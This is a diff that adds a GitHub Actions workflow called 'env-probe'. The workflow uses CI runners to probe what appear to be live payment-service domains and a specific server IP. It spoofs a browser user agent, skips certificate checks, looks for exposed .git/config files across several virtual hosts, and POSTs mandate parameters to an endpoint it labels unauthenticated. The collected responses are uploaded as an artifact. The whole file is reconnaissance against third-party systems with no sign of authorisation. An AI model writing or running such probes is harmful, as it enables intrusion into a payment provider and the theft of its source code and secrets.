@@ -1,0 +1,44 @@
+name: env-probe
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: run
+        run: |
+          mkdir -p out
+          UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/124.0"
+          echo "runner ip: $(curl -s -m 10 https://api.ipify.org)" | tee out/ip.txt
+          date -u | tee -a out/ip.txt
+
+          # baseline via 443 direct
+          curl -sk -m 15 -A "$UA" -o out/robots.txt -w 'robots443 %{http_code} %{size_download} %{time_total}\n' https://www.betterpay.me/robots.txt | tee out/log.txt
+
+          # port 8080 (plain + TLS) root with Host
+          curl -s -m 15 -A "$UA" -H 'Host: www.betterpay.me' -D out/h8080.txt -o out/b8080.txt -w '8080root %{http_code} %{size_download} %{time_total}\n' http://128.199.146.120:8080/ | tee -a out/log.txt
+          curl -sk -m 15 -A "$UA" -H 'Host: www.betterpay.me' -D out/h8080s.txt -o out/b8080s.txt -w '8080sroot %{http_code} %{size_download} %{time_total}\n' https://128.199.146.120:8080/ | tee -a out/log.txt
+
+          # .git via 8080 and 443 across vhosts
+          for H in www.betterpay.me www.qlicknpay.com www.bizspace2u.com demo.betterpay.me rpp.betterpay.me va.betterpay.me; do
+            curl -s -m 12 -A "$UA" -H "Host: $H" -o "out/git8080_${H}.out" -w "8080 .git/config [$H] %{http_code} %{size_download}\n" http://128.199.146.120:8080/.git/config | tee -a out/log.txt
+            sleep 1
+            curl -sk -m 12 -A "$UA" --resolve "$H:443:128.199.146.120" -o "out/git443_${H}.out" -w "443 .git/config [$H] %{http_code} %{size_download}\n" "https://$H/.git/config" | tee -a out/log.txt
+            sleep 1
+          done
+
+          # .git dir oracle on 8080 for /v2
+          curl -s -m 12 -A "$UA" -H 'Host: www.betterpay.me' -D out/v2git8080.h -o out/v2git8080.b -w '8080 /v2/.git/ %{http_code} %{size_download}\n' http://128.199.146.120:8080/v2/.git/ | tee -a out/log.txt
+
+          # unauthenticated mandate endpoint POST (validation probe only)
+          curl -sk -m 15 -A "$UA" -X POST --data 'simulation=1&app_type=newapp&fpx_msgType=AD&fpx_msgToken=01&fpx_sellerExId=EX00009541&fpx_sellerId=TEST123&subscriber_id=123' -o out/sad.txt -w 'sad_post %{http_code} %{size_download}\n' https://www.betterpay.me/merchant/mandate/process/sending_ad_details.php | tee -a out/log.txt
+
+          echo "--- sizes ---" | tee -a out/log.txt
+          wc -c out/* | tail -30 | tee -a out/log.txt
+      - uses: actions/upload-artifact@v4
+        with:
+          name: probe-out
+          path: out
+          if-no-files-found: error
